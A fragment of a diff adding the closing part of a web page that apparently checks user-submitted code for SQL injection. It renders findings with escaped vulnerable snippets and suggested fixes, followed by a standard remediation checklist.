+                output.innerHTML = `<div class="no-issues">✅ No obvious SQL injection patterns detected in your ${getLangName(selectedLang)} code!<br><small style="color:var(--text2)">This doesn't guarantee safety — consider a professional code audit for critical applications.</small></div>`;
+                return;
+            }
+
+            output.innerHTML = `<div class="card-title" style="margin-bottom:12px">🔧 Found ${findings.length} Issue${findings.length > 1 ? 's' : ''}</div>` +
+                findings.map((f, i) => `
+                    <div class="fix-card">
+                        <div class="fix-card-header">
+                            <span style="font-weight:700;font-size:13px">Issue #${i + 1}: ${esc(f.pattern)}</span>
+                            <span class="fix-severity" style="background:var(--red-d);color:var(--red);border:1px solid rgba(239,68,68,.3)">VULNERABLE</span>
+                        </div>
+                        <div class="fix-vuln-code"><pre class="fix-code-block">${esc(f.matched)}</pre></div>
+                        <div class="fix-safe-code"><pre class="fix-code-block">${esc(f.fix)}</pre></div>
+                        <div class="fix-explanation">💡 ${esc(f.explanation)}</div>
+                    </div>
+                `).join('') +
+                `<div class="card" style="margin-top:16px;text-align:center">
+                    <div style="font-size:14px;font-weight:600;color:var(--green);margin-bottom:8px">📋 General Remediation Checklist</div>
+                    <div style="text-align:left;font-size:12px;color:var(--text2);line-height:2">
+                        ✅ Use <strong>parameterized queries / prepared statements</strong> everywhere<br>
+                        ✅ <strong>Validate input types</strong> (expect integer? use parseInt/intval)<br>
+                        ✅ <strong>Whitelist</strong> allowed values for sort columns, table names<br>
+                        ✅ Use an <strong>ORM</strong> (Eloquent, SQLAlchemy, Sequelize, etc.) when possible<br>
+                        ✅ Set <strong>least-privilege DB accounts</strong> (no DROP/ALTER permissions)<br>
+                        ✅ Enable <strong>WAF rules</strong> as an extra layer of defense<br>
+                        ✅ <strong>Log & monitor</strong> suspicious query patterns
+                    </div>
+                </div>`;
+        }
+
+        function getLangName(lang) {
+            return { php: 'PHP', python: 'Python', node: 'Node.js', java: 'Java', csharp: 'C# .NET', ruby: 'Ruby', go: 'Go' }[lang] || lang;
+        }
+    </script>
+</body>
+
+</html>
